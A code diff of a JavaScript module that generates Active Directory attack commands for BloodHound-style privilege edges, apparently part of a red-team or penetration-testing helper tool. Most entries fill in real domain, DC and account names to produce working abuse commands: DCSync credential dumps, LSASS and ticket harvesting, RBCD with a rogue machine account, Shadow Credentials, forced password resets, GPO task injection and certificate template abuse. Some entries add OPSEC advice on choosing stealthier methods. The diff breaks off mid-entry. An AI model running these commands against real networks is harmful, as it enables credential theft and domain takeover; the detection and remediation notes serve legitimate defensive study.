@@ -1,173 +1,647 @@
+function stripDomain(name) {
+  if (!name) return "";
+  const at = name.indexOf("@");
+  return at > 0 ? name.slice(0, at) : name;
+}
+
+function samFromPrincipal(name, fallback = "user") {
+  const clean = stripDomain((name || "").trim());
+  if (!clean) return fallback;
+  return clean.replace(/\$$/, "");
+}
+
+function computerSam(name, fallback = "TARGET$") {
+  const clean = stripDomain((name || "").trim());
+  if (!clean) return fallback;
+  const host = clean.split(".")[0];
+  return host.endsWith("$") ? host : `${host}$`;
+}
+
 export const EDGE_INTEL = {
+  GetChanges: {
+    category: "ACL Abuse",
+    mitre: "T1003.006 (DRSUAPI Replication Privilege)",
+    summary: "Principal holds DS-Replication-Get-Changes on the Domain object. Combined with GetChangesAll (or GetChangesInFilteredSet for RODC), enables full DCSync.",
+    linuxAbuse: ({ srcSam, dom, dc }) =>
+      `# Requires both GetChanges + GetChangesAll for full NTDS dump:\nnxc ldap ${dc} -u '${srcSam}' -p '<pass>' --dcsync\nimpacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`,
+    windowsAbuse: ({ dom }) =>
+      `lsadump::dcsync /domain:${dom} /user:krbtgt`,
+    opsec: "Single GetChanges ACE alone cannot replicate secrets without GetChangesAll; when combined, logs Event ID 4662 (1131f6ad / 1131f6aa).",
+    remediation: "Audit domain root replication ACEs and revoke DS-Replication-Get-Changes from non-DC accounts.",
+    references: ["BloodHound CE Edge: GetChanges"]
+  },
+
+  GetChangesAll: {
+    category: "ACL Abuse",
+    mitre: "T1003.006 (DRSUAPI Replication Privilege)",
+    summary: "Principal holds DS-Replication-Get-Changes-All on the Domain object, permitting secret replication alongside GetChanges.",
+    linuxAbuse: ({ srcSam, dom, dc }) =>
+      `nxc ldap ${dc} -u '${srcSam}' -p '<pass>' --dcsync\nimpacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`,
+    windowsAbuse: ({ dom }) =>
+      `lsadump::dcsync /domain:${dom} /user:Administrator`,
+    opsec: "Generates DRSUAPI GetNCChanges Event ID 4662 with GUID 1131f6aa-9c07-11d1-f79f-00c04fc2dcd2.",
+    remediation: "Revoke DS-Replication-Get-Changes-All from non-Domain Controller principals on domain root.",
+    references: ["BloodHound CE Edge: GetChangesAll"]
+  },
+
+  AdminTo: {
+    category: "Privilege & Execution",
+    mitre: "T1021.002 (SMB / Windows Admin Shares)",
+    summary: "Principal has local Administrator rights on the target computer, enabling remote command execution, SAM/LSA/LSASS credential harvesting, and token theft.",
+    linuxAbuse: ({ srcSam, tgtName, dom }) => {
+      const host = stripDomain(tgtName);
+      return `# Dump local SAM/LSA secrets or run SMB/WMI shell\n` +
+        `nxc smb ${host} -u '${srcSam}' -p '<pass>' -d ${dom} --sam --lsa\n` +
+        `impacket-secretsdump '${dom}/${srcSam}:<pass>'@${host}\n` +
+        `impacket-wmiexec '${dom}/${srcSam}:<pass>'@${host}`;
+    },
+    windowsAbuse: ({ tgtName }) => {
+      const host = stripDomain(tgtName);
+      return `# Remote execution / credential harvest\nPsExec.exe \\\\${host} -s cmd.exe\nInvoke-Command -ComputerName ${host} -ScriptBlock { whoami }`;
+    },
+    opsec: "Remote execution creates service installation Event ID 7045 / 4697 (PsExec/smbexec) or WMI process spawn Event ID 4688; prefer wmiexec/dcomexec or DPAPI/LSA reads over noisy service binaries.",
+    remediation: "Remove broad domain groups from local Administrators using Restricted Groups / LAPS and enforce Tier-based workstation segregation.",
+    references: ["BloodHound CE Edge: AdminTo", "MITRE ATT&CK T1021.002"]
+  },
+
+  CanRDP: {
+    category: "Remote Access",
+    mitre: "T1021.001 (Remote Desktop Protocol)",
+    summary: "Principal belongs to Remote Desktop Users or holds RDP logon permission on the target host.",
+    linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `xfreerdp3 /v:${stripDomain(tgtName)} /u:'${srcSam}' /d:${dom} /p:'<pass>' /cert:ignore\n` +
+      `# Or Pass-the-Hash (Restricted Admin mode):\nxfreerdp3 /v:${stripDomain(tgtName)} /u:'${srcSam}' /d:${dom} /pth:<nt_hash>`,
+    windowsAbuse: ({ tgtName }) =>
+      `mstsc.exe /v:${stripDomain(tgtName)}`,
+    opsec: "Interactive RDP generates Logon Type 10 (Event ID 4624) and TerminalServices Session Manager events (Event ID 21/25).",
+    remediation: "Restrict Remote Desktop Users to dedicated jumpbox/server administration groups and require NLA + Tiered MFA.",
+    references: ["BloodHound CE Edge: CanRDP"]
+  },
+
+  CanPSRemote: {
+    category: "Remote Access",
+    mitre: "T1021.006 (Windows Remote Management)",
+    summary: "Principal holds WinRM / PowerShell Remoting execution privileges on the target computer.",
+    linuxAbuse: ({ srcSam, tgtName }) =>
+      `evil-winrm -i ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>'\n` +
+      `nxc winrm ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>' -X whoami`,
+    windowsAbuse: ({ tgtName }) =>
+      `Enter-PSSession -ComputerName '${stripDomain(tgtName)}'`,
+    opsec: "Generates WinRM Event IDs 91/168 and PowerShell ScriptBlock Logging (Event ID 4104).",
+    remediation: "Restrict Remote Management Users group and enforce JEA (Just Enough Administration) endpoints.",
+    references: ["BloodHound CE Edge: CanPSRemote"]
+  },
+
+  ExecuteDCOM: {
+    category: "Remote Access",
+    mitre: "T1021.003 (Distributed Component Object Model)",
+    summary: "Principal is allowed to instantiate DCOM objects remotely on the target host for lateral movement.",
+    linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `impacket-dcomexec '${dom}/${srcSam}:<pass>'@${stripDomain(tgtName)} -object MMC20`,
+    windowsAbuse: ({ tgtName }) =>
+      `$com = [Type]::GetTypeFromProgID("MMC20.Application","${stripDomain(tgtName)}"); $obj = [Activator]::CreateInstance($com); $obj.Document.ActiveView.ExecuteShellCommand("cmd.exe",$null,"/c whoami","7")`,
+    opsec: "Spawns child processes from mmc.exe / wmiprvse.exe / dllhost.exe under Logon Type 3 (Network).",
+    remediation: "Remove unauthorized principals from Distributed COM Users and tighten DCOM launch/activation permissions via Component Services.",
+    references: ["BloodHound CE Edge: ExecuteDCOM"]
+  },
+
+  HasSession: {
+    category: "Session Harvest",
+    mitre: "T1550 / T1003.001 (Credential & Token Harvesting)",
+    summary: "Privileged user currently maintains an active logon session on this host. Compromising local Admin on the host exposes cached credentials or Kerberos TGTs.",
+    linuxAbuse: ({ srcName, tgtName, tgtKind, dom }) => {
+      const host = stripDomain(tgtKind === "Computer" ? tgtName : srcName);
+      return `# Dump LSASS memory / Kerberos tickets if admin on ${host}:\n` +
+        `nxc smb ${host} -u '<admin>' -p '<pass>' -d ${dom} -M lsassy\n` +
+        `nxc smb ${host} -u '<admin>' -p '<pass>' -d ${dom} -M nanodump`;
+    },
+    windowsAbuse: () =>
+      `# On target host as local Admin:\nRubeus.exe dump /nowrap\nmimikatz.exe "privilege::debug" "sekurlsa::tickets /export"`,
+    opsec: "LSASS process access (Sysmon Event ID 10 -> lsass.exe) triggers EDR detections quickly; prefer credential delegation or DPAPI decryption when possible.",
+    remediation: "Prevent Tier-0 principals from logging onto Tier-1/Tier-2 hosts, enable Credential Guard, and place admins in Protected Users.",
+    references: ["BloodHound CE Edge: HasSession"]
+  },
+
+  AllExtendedRights: {
+    category: "ACL Abuse",
+    mitre: "T1098 / T1003.006 (All Extended Rights Manipulation)",
+    summary: "Principal possesses All-Extended-Rights over the target (Password Reset on users, DCSync on domain, Certificate-Enrollment on templates, LAPS read on computers).",
+    linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
+      const tgtClean = stripDomain(tgtName);
+      if (tgtKind === "Domain") {
+        return `nxc ldap ${dc} -u '${srcSam}' -p '<pass>' --dcsync\nimpacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`;
+      }
+      if (tgtKind === "Computer") {
+        return `nxc smb ${tgtClean} -u '${srcSam}' -p '<pass>' --laps`;
+      }
+      return `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set password '${tgtClean}' 'TempP@ss2026!'`;
+    },
+    windowsAbuse: ({ tgtName, tgtKind, dom }) => {
+      const tgtClean = stripDomain(tgtName);
+      if (tgtKind === "Domain") return `lsadump::dcsync /domain:${dom} /user:krbtgt`;
+      return `Set-DomainUserPassword -Identity '${tgtClean}' -AccountPassword (ConvertTo-SecureString 'TempP@ss2026!' -AsPlainText -Force)`;
+    },
+    opsec: "Generates Event ID 4724 (password reset) or Event ID 4662 (DRSUAPI replication / LAPS read).",
+    remediation: "Replace All-Extended-Rights ACE with explicit minimal rights (if any).",
+    references: ["BloodHound CE Edge: AllExtendedRights"]
+  },
+
+  WriteAccountRestrictions: {
+    category: "ACL Abuse",
+    mitre: "T1098 (RBCD Attribute Manipulation)",
+    summary: "Permits writing msDS-AllowedToActOnBehalfOfOtherIdentity on the target computer to execute Resource-Based Constrained Delegation (RBCD).",
+    linuxAbuse: ({ srcSam, tgtName, dom, dc }) => {
+      const comp = computerSam(tgtName);
+      return `impacket-addcomputer -computer-name 'EVILPC$' -computer-pass 'Pass123!' -dc-ip ${dc} '${dom}/${srcSam}:<pass>'\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${comp}' 'EVILPC$'\n` +
+        `impacket-getST -spn 'cifs/${stripDomain(tgtName)}' -impersonate Administrator -dc-ip ${dc} '${dom}/EVILPC$:Pass123!'`;
+    },
+    windowsAbuse: ({ tgtName }) =>
+      `New-MachineAccount -MachineAccount EVILPC -Password (ConvertTo-SecureString 'Pass123!' -AsPlainText -Force)\n` +
+      `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer 'EVILPC')\n` +
+      `Rubeus.exe s4u /user:EVILPC$ /rc4:<evilpc_nt> /impersonateuser:Administrator /msdsspn:cifs/${stripDomain(tgtName)} /ptt`,
+    opsec: "Triggers Event ID 4741 (machine account created) + 5136 (msDS-AllowedToActOnBehalfOfOtherIdentity) + 4769 S4U2Proxy.",
+    remediation: "Set ms-DS-MachineAccountQuota = 0 and revoke msDS-AllowedToActOnBehalfOfOtherIdentity write ACEs.",
+    references: ["BloodHound CE Edge: WriteAccountRestrictions"]
+  },
+
+  UnconstrainedDelegation: {
+    category: "Delegation",
+    mitre: "T1558 (Kerberos TGT Capture via Unconstrained Delegation)",
+    summary: "Computer trusts incoming Kerberos TGT forwarding (TRUSTED_FOR_DELEGATION). Coercing a DC or Tier-0 principal to authenticate leaks a forwardable Tier-0 TGT in LSASS.",
+    linuxAbuse: ({ tgtName, dc }) =>
+      `# Terminal 1: Listen for coerced Kerberos TGT\n` +
+      `impacket-krbrelayx -hashes :<comp_nt>\n` +
+      `# Terminal 2: Coerce Domain Controller toward ${stripDomain(tgtName)}\n` +
+      `nxc smb ${dc} -u '<user>' -p '<pass>' -M coerce_plus -o LISTENER=${stripDomain(tgtName)}`,
+    windowsAbuse: () =>
+      `# Capture incoming TGTs on the unconstrained host:\nRubeus.exe monitor /interval:5 /nowrap`,
+    opsec: "RPC coercion traffic (MS-EFSR / MS-RPRN) followed by Event ID 4769/4624 forwarding a DC TGT to a workstation/member server.",
+    remediation: "Disable TrustedForDelegation on non-DC hosts and replace with Constrained Delegation (without Protocol Transition where unneeded).",
+    references: ["BloodHound CE Edge: UnconstrainedDelegation"]
+  },
+
   DCSync: {
     category: "ACL Abuse",
-    summary: "Principal holds DS-Replication-Get-Changes and DS-Replication-Get-Changes-All on the Domain head, allowing full NTDS credential replication from any Domain Controller.",
-    linuxAbuse: (s, t) => `impacket-secretsdump '${t}/${s}:<password>@<dc_ip>' -just-dc-ntlm`,
-    windowsAbuse: () => `lsadump::dcsync /domain:<domain> /user:krbtgt`,
-    opsec: "Generates DC replication traffic (DRSUAPI GetNCChanges). Monitor Event ID 4662 (object access on domainDNS) from non-DC IPs and Event ID 4624/4672 from unusual hosts.",
-    remediation: "Remove DS-Replication-Get-Changes(-All) and Replicating Directory Changes In Filtered Set ACEs from non-DC principals."
+    mitre: "T1003.006 (OS Credential Dumping: DCSync)",
+    summary: "Principal holds DS-Replication-Get-Changes and DS-Replication-Get-Changes-All on the Domain object, permitting full NTDS.dit credential replication via DRSUAPI.",
+    linuxAbuse: ({ srcSam, dom, dc }) =>
+      `# NetExec / Impacket secretsdump (dump krbtgt & all hashes)\n` +
+      `nxc ldap ${dc} -u '${srcSam}' -p '<pass>' --dcsync\n` +
+      `impacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`,
+    windowsAbuse: ({ dom }) =>
+      `# Mimikatz DCSync\nlsadump::dcsync /domain:${dom} /user:krbtgt\nlsadump::dcsync /domain:${dom} /user:Administrator`,
+    opsec: "Generates DRSUAPI GetNCChanges replication requests from a non-DC IP. Triggers Event ID 4662 (1131f6ad / 1131f6aa GUID access on domainDNS) and network IDS alerts for DRSUAPI from workstations.",
+    remediation: "Remove DS-Replication-Get-Changes(-All) and Replicating Directory Changes In Filtered Set ACEs from non-DC accounts on the domain root.",
+    references: ["BloodHound CE Edge: DCSync", "MITRE ATT&CK T1003.006"]
   },
+
   GenericAll: {
     category: "ACL Abuse",
-    summary: "Full control over the target object. Allows password reset, Shadow Credentials, SPN injection (Targeted Kerberoasting), group membership modification, or DACL overwrite.",
-    linuxAbuse: (s, t) => `bloodyAD -d <domain> -u '${s}' -p '<pass>' --host <dc> add genericAll '${t}' '${s}'\n# Or set password / Shadow Credentials:\ncertipy shadow auto -u '${s}@<domain>' -p '<pass>' -account '${t}'`,
-    windowsAbuse: (s, t) => `Set-DomainObject -Identity '${t}' -Set @{serviceprincipalname='http/fake'}\nAdd-DomainGroupMember -Identity '${t}' -Members '${s}'`,
-    opsec: "DACL/property writes emit Event ID 5136 (Directory Service Changes) and 4662. Shadow Credentials emit 5136 on msDS-KeyCredentialLink followed by PKINIT TGT (4768).",
-    remediation: "Remove GenericAll ACE or restrict scope via explicit property-level delegations on non-Tier-0 OUs."
+    mitre: "T1098 / T1222 (Account & DACL Manipulation)",
+    summary: "Full control over the target object. Exact exploitation depends on target object type (Group: AddMember, User: Shadow Credentials / Targeted Kerberoast / Password Reset, Computer: RBCD, GPO: Task Injection, CertTemplate: ESC4, Domain: DCSync).",
+    linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
+      const tgtClean = stripDomain(tgtName);
+      if (tgtKind === "Group") {
+        return `# Add controlled account to target group\nbloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add groupMember '${tgtClean}' '${srcSam}'`;
+      }
+      if (tgtKind === "Computer") {
+        const comp = computerSam(tgtName);
+        return `# Step 1: Create attacker computer & configure RBCD\n` +
+          `impacket-addcomputer -computer-name 'EVILPC$' -computer-pass 'Pass123!' -dc-ip ${dc} '${dom}/${srcSam}:<pass>'\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${comp}' 'EVILPC$'\n` +
+          `# Step 2: Impersonate Administrator to target\n` +
+          `impacket-getST -spn 'cifs/${tgtClean}' -impersonate Administrator -dc-ip ${dc} '${dom}/EVILPC$:Pass123!'`;
+      }
+      if (tgtKind === "GPO") {
+        return `# Push immediate scheduled task to OU computers via GPO\npygpoabuse.py '${dom}/${srcSam}:<pass>' -gpo-id '${tgtClean}' -powershell`;
+      }
+      if (tgtKind === "CertTemplate") {
+        return `# Convert template into ESC1 & enroll as Administrator\ncertipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip ${dc} -template '${tgtClean}' -save-old\ncertipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip ${dc} -ca <ca_name> -template '${tgtClean}' -upn 'administrator@${dom}'`;
+      }
+      if (tgtKind === "Domain") {
+        return `# Step 1: Grant DCSync & Step 2: Dump NTDS\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add dcsync '${srcSam}'\n` +
+          `impacket-secretsdump '${dom}/${srcSam}:<pass>'@${dc} -just-dc-ntlm`;
+      }
+      return `# Option A (stealthy): Shadow Credentials (PKINIT)\n` +
+        `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip ${dc} -account '${tgtClean}'\n` +
+        `# Option B: Targeted Kerberoasting\n` +
+        `targetedKerberoast.py -d ${dom} -u '${srcSam}' -p '<pass>' --dc-ip ${dc} --target-user '${tgtClean}'`;
+    },
+    windowsAbuse: ({ srcSam, tgtName, tgtKind }) => {
+      const tgtClean = stripDomain(tgtName);
+      if (tgtKind === "Group") {
+        return `Add-DomainGroupMember -Identity '${tgtClean}' -Members '${srcSam}'`;
+      }
+      if (tgtKind === "Computer") {
+        return `New-MachineAccount -MachineAccount EVILPC -Password (ConvertTo-SecureString 'Pass123!' -AsPlainText -Force)\nSet-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer 'EVILPC')`;
+      }
+      if (tgtKind === "GPO") {
+        return `SharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${srcSam} /add" --GPOName "${tgtClean}"`;
+      }
+      return `# Shadow Credentials via Whisker or Targeted Kerberoast\nWhisker.exe add /target:${tgtClean}\nSet-DomainObject -Identity '${tgtClean}' -Set @{serviceprincipalname='http/svc'}`;
+    },
+    opsec: "Attribute and DACL changes trigger Event ID 5136 (Directory Service Changes) and 4662. Prefer Shadow Credentials over password reset on active accounts to preserve user sessions.",
+    remediation: "Remove GenericAll ACE for non-Tier-0 principals and delegate only scoped attributes where operationally required.",
+    references: ["BloodHound CE Edge: GenericAll", "MITRE ATT&CK T1098"]
   },
+
   WriteDacl: {
     category: "ACL Abuse",
-    summary: "Allows modifying the target's Discretionary ACL (DACL) to grant GenericAll, DCSync, WriteProperty, or Enrollment rights to any attacker-controlled principal.",
-    linuxAbuse: (s, t) => `bloodyAD -d <domain> -u '${s}' -p '<pass>' --host <dc> add genericAll '${t}' '${s}'`,
-    windowsAbuse: (s, t) => `Add-DomainObjectAcl -TargetIdentity '${t}' -PrincipalIdentity '${s}' -Rights All`,
-    opsec: "Generates Event ID 5136 (ntSecurityDescriptor modified) and Event ID 4670 (Permissions on an object were changed).",
-    remediation: "Revoke WriteDacl permission for non-Tier-0 principals and verify AdminSDHolder inheritance."
+    mitre: "T1222.001 (Windows File & Directory / AD Permissions Modification)",
+    summary: "Allows modifying the target object's DACL to grant GenericAll, DCSync, AddMember, or Enrollment permissions to an attacker-controlled account.",
+    linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
+      const tgtClean = stripDomain(tgtName);
+      const followUp = tgtKind === "Group"
+        ? `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add groupMember '${tgtClean}' '${srcSam}'`
+        : (tgtKind === "Domain"
+          ? `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add dcsync '${srcSam}'`
+          : `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip ${dc} -account '${tgtClean}'`);
+      return `# Step 1: Grant GenericAll on target DACL\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${tgtClean}' '${srcSam}'\n` +
+        `# Step 2: Execute target privilege\n${followUp}`;
+    },
+    windowsAbuse: ({ srcSam, tgtName }) =>
+      `Add-DomainObjectAcl -TargetIdentity '${stripDomain(tgtName)}' -PrincipalIdentity '${srcSam}' -Rights All`,
+    opsec: "Triggers Event ID 5136 (ntSecurityDescriptor attribute modified) and Event ID 4670 (Permissions on an object were changed).",
+    remediation: "Revoke WriteDacl permission for non-Tier-0 principals and audit AdminSDHolder protected objects.",
+    references: ["BloodHound CE Edge: WriteDacl", "MITRE ATT&CK T1222.001"]
   },
+
   WriteOwner: {
     category: "ACL Abuse",
-    summary: "Allows taking ownership of the target object, which implicitly enables READ_CONTROL/WRITE_DAC to grant full privileges.",
-    linuxAbuse: (s, t) => `bloodyAD -d <domain> -u '${s}' -p '<pass>' --host <dc> set owner '${t}' '${s}'`,
-    windowsAbuse: (s, t) => `Set-DomainObjectOwner -Identity '${t}' -OwnerIdentity '${s}'`,
-    opsec: "Triggers Event ID 5136 / 4670 when Owner SID changes. Immediate alert if owner changes on a Tier-0 group, GPO, or template.",
-    remediation: "Restore Tier-0 owner (Domain Admins / SYSTEM) and remove WriteOwner ACE from non-privileged principals."
+    mitre: "T1222.001 (Take Ownership & Modify DACL)",
+    summary: "Permits changing the target object's Owner SID. As object owner, the attacker gains implicit WRITE_DAC rights to assign full control.",
+    linuxAbuse: ({ srcSam, tgtName, dom, dc }) => {
+      const tgtClean = stripDomain(tgtName);
+      return `# Step 1: Take ownership\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set owner '${tgtClean}' '${srcSam}'\n` +
+        `# Step 2: Grant GenericAll & restore owner if needed\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${tgtClean}' '${srcSam}'`;
+    },
+    windowsAbuse: ({ srcSam, tgtName }) =>
+      `Set-DomainObjectOwner -Identity '${stripDomain(tgtName)}' -OwnerIdentity '${srcSam}'\nAdd-DomainObjectAcl -TargetIdentity '${stripDomain(tgtName)}' -PrincipalIdentity '${srcSam}' -Rights All`,
+    opsec: "Emits Event ID 5136 / 4670 when nTSecurityDescriptor Owner changes. High-severity alert on Tier-0 groups, GPOs, or templates.",
+    remediation: "Restore Tier-0 owner (Domain Admins / Enterprise Admins) and remove WriteOwner ACE from non-privileged principals.",
+    references: ["BloodHound CE Edge: WriteOwner"]
   },
+
+  Owns: {
+    category: "ACL Abuse",
+    mitre: "T1222.001 (Implicit Owner DACL Control)",
+    summary: "Principal already owns the target AD object, granting implicit READ_CONTROL and WRITE_DAC rights to modify its permissions regardless of explicit deny ACEs.",
+    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
+      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${stripDomain(tgtName)}' '${srcSam}'`,
+    windowsAbuse: ({ srcSam, tgtName }) =>
+      `Add-DomainObjectAcl -TargetIdentity '${stripDomain(tgtName)}' -PrincipalIdentity '${srcSam}' -Rights All`,
+    opsec: "DACL update triggers Event ID 5136 / 4670.",
+    remediation: "Reassign object owner to Domain Admins or Enterprise Admins.",
+    references: ["BloodHound CE Edge: Owns"]
+  },
+
   GenericWrite: {
     category: "ACL Abuse",
-    summary: "Permits writing non-protected attributes including msDS-KeyCredentialLink (Shadow Credentials), servicePrincipalName (Targeted Kerberoast), or msDS-AllowedToActOnBehalfOfOtherIdentity (RBCD).",
-    linuxAbuse: (s, t) => `certipy shadow auto -u '${s}@<domain>' -p '<pass>' -account '${t}'\n# Or Targeted Kerberoast:\npython3 targetedKerberoast.py -d <domain> -u '${s}' -p '<pass>' --target-user '${t}'`,
-    windowsAbuse: (s, t) => `Whisker.exe add /target:${t} /domain:<domain>`,
-    opsec: "Event ID 5136 records attribute writes on msDS-KeyCredentialLink, servicePrincipalName, or RBCD descriptors.",
-    remediation: "Remove GenericWrite ACE and audit attribute-level write permissions."
+    mitre: "T1098 (Account Manipulation: Additional Cloud/Shadow/SPN Credentials)",
+    summary: "Permits modifying non-protected attributes such as msDS-KeyCredentialLink (Shadow Credentials), servicePrincipalName (Targeted Kerberoasting), or RBCD.",
+    linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
+      const tgtClean = stripDomain(tgtName);
+      if (tgtKind === "Computer") {
+        return `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${computerSam(tgtName)}' 'EVILPC$'\n` +
+          `impacket-getST -spn 'cifs/${tgtClean}' -impersonate Administrator -dc-ip ${dc} '${dom}/EVILPC$:Pass123!'`;
+      }
+      return `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip ${dc} -account '${tgtClean}'\n` +
+        `# Or Targeted Kerberoasting:\ntargetedKerberoast.py -d ${dom} -u '${srcSam}' -p '<pass>' --dc-ip ${dc} --target-user '${tgtClean}'`;
+    },
+    windowsAbuse: ({ tgtName }) =>
+      `Whisker.exe add /target:${stripDomain(tgtName)}`,
+    opsec: "Triggers Event ID 5136 recording exact attribute writes (msDS-KeyCredentialLink, servicePrincipalName, or RBCD).",
+    remediation: "Remove GenericWrite ACE from non-Tier-0 accounts and audit attribute write delegations.",
+    references: ["BloodHound CE Edge: GenericWrite"]
   },
+
   ForceChangePassword: {
     category: "ACL Abuse",
-    summary: "Allows resetting the target user's password without knowing their current password, enabling immediate account takeover.",
-    linuxAbuse: (s, t) => `bloodyAD -d <domain> -u '${s}' -p '<pass>' --host <dc> set password '${t}' 'TempP@ss2026!'`,
-    windowsAbuse: (s, t) => `Set-DomainUserPassword -Identity '${t}' -AccountPassword (ConvertTo-SecureString 'TempP@ss2026!' -AsPlainText -Force)`,
-    opsec: "Loud for active users (locks out valid user sessions) and logs Event ID 4724 (An attempt was made to reset an account's password).",
-    remediation: "Remove User-Force-Change-Password extended right from non-helpdesk/non-Tier-0 principals."
+    mitre: "T1098 (Password Reset)",
+    summary: "Permits resetting the target account password without knowing its existing password, granting immediate account takeover.",
+    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
+      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set password '${stripDomain(tgtName)}' 'TempP@ss2026!'\n` +
+      `# Or via rpcclient:\nrpcclient -U '${dom}/${srcSam}%<pass>' ${dc} -c "setuserinfo2 ${stripDomain(tgtName)} 23 'TempP@ss2026!'"`,
+    windowsAbuse: ({ tgtName }) =>
+      `Set-DomainUserPassword -Identity '${stripDomain(tgtName)}' -AccountPassword (ConvertTo-SecureString 'TempP@ss2026!' -AsPlainText -Force)`,
+    opsec: "Loud on active user accounts (invalidates current password & sessions). Triggers Event ID 4724 (Attempt to reset an account's password).",
+    remediation: "Remove User-Force-Change-Password extended right from non-Tier-0 or non-helpdesk principals.",
+    references: ["BloodHound CE Edge: ForceChangePassword"]
   },
+
   AddMember: {
     category: "ACL Abuse",
-    summary: "Allows adding arbitrary principals (including attacker-controlled accounts) into the target security group, inheriting all its privileges.",
-    linuxAbuse: (s, t) => `bloodyAD -d <domain> -u '${s}' -p '<pass>' --host <dc> add groupMember '${t}' '${s}'`,
-    windowsAbuse: (s, t) => `Add-DomainGroupMember -Identity '${t}' -Members '${s}'`,
-    opsec: "Logs Event ID 4728 / 4732 / 4756 (Member added to security-enabled group) and Event ID 5136.",
-    remediation: "Remove WriteProperty(member) ACE on privileged or nested Tier-0 groups."
+    mitre: "T1098 (Security Group Membership Manipulation)",
+    summary: "Permits adding principals into the target security group, inheriting all group ACLs and Tier-0 memberships.",
+    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
+      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add groupMember '${stripDomain(tgtName)}' '${srcSam}'`,
+    windowsAbuse: ({ srcSam, tgtName }) =>
+      `Add-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Members '${srcSam}'`,
+    opsec: "Logs Event ID 4728 (Global), 4732 (Local), or 4756 (Universal) + Event ID 5136 on member attribute.",
+    remediation: "Remove WriteProperty(member) ACE on privileged or nested Tier-0 groups.",
+    references: ["BloodHound CE Edge: AddMember"]
   },
+
   AddKeyCredentialLink: {
     category: "ACL Abuse",
-    summary: "Allows writing an X.509 public key to msDS-KeyCredentialLink to authenticate via Kerberos PKINIT (Shadow Credentials) without altering the user's password.",
-    linuxAbuse: (s, t) => `certipy shadow auto -u '${s}@<domain>' -p '<pass>' -account '${t}'`,
-    windowsAbuse: (s, t) => `Whisker.exe add /target:${t}`,
-    opsec: "Stealthier than password reset (preserves user password), but logs Event ID 5136 on msDS-KeyCredentialLink and Event ID 4768 PKINIT auth.",
-    remediation: "Remove WriteProperty(msDS-KeyCredentialLink) ACE from non-Tier-0 accounts."
+    mitre: "T1098.005 (Device / KeyCredentialLink Registration)",
+    summary: "Allows writing an X.509 certificate public key to msDS-KeyCredentialLink to authenticate via Kerberos PKINIT and extract the NT hash without changing the password.",
+    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
+      `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip ${dc} -account '${stripDomain(tgtName)}'`,
+    windowsAbuse: ({ tgtName }) =>
+      `Whisker.exe add /target:${stripDomain(tgtName)}`,
+    opsec: "Preserves the user's password (stealthy), but logs Event ID 5136 on msDS-KeyCredentialLink and Event ID 4768 PKINIT TGT issuance.",
+    remediation: "Remove WriteProperty(msDS-KeyCredentialLink) ACE from non-Tier-0 accounts.",
+    references: ["BloodHound CE Edge: AddKeyCredentialLink", "MITRE ATT&CK T1098.005"]
   },
+
   WriteSPN: {
     category: "ACL Abuse",
-    summary: "Allows setting a ServicePrincipalName on the target user so an attacker can request and crack a Kerberoastable TGS ticket offline.",
-    linuxAbuse: (s, t) => `targetedKerberoast.py -d <domain> -u '${s}' -p '<pass>' --target-user '${t}'`,
-    windowsAbuse: (s, t) => `Set-DomainObject -Identity '${t}' -Set @{serviceprincipalname='http/svc'}`,
-    opsec: "Event ID 5136 (servicePrincipalName modified) + Event ID 4769 (RC4/AES TGS request).",
-    remediation: "Remove WriteProperty(servicePrincipalName) ACE and enforce AES-only Kerberos + long passwords."
+    mitre: "T1558.003 (Targeted Kerberoasting)",
+    summary: "Permits writing servicePrincipalName onto a user account, making it Kerberoastable to extract an offline-crackable TGS hash.",
+    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
